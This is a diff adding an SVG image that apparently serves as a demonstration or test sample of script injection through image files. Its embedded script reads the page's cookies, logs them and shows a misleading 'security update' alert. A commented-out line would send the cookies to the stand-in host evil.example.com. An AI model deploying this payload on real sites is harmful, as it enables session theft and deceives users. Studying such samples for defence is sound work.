@@ -1,0 +1,18 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="300" height="200">
+  <rect width="300" height="200" fill="#FF9800"/>
+  <text x="150" y="100" text-anchor="middle" fill="white" font-size="18">重要な通知</text>
+  <script type="text/javascript">
+    <![CDATA[
+    // Cookie盗み出しの疑似コード
+    // 実際の攻撃では、外部サーバーに送信される
+    var cookies = document.cookie;
+    console.log('Stolen cookies:', cookies);
+
+    // 外部サーバーへの送信を試みる（デモ用にコメントアウト）
+    // fetch('https://evil.example.com/steal?data=' + encodeURIComponent(cookies));
+
+    // ユーザーを騙すためのアラート
+    alert('セキュリティ更新が必要です。Cookie情報: ' + cookies);
+    ]]>
+  </script>
+</svg>
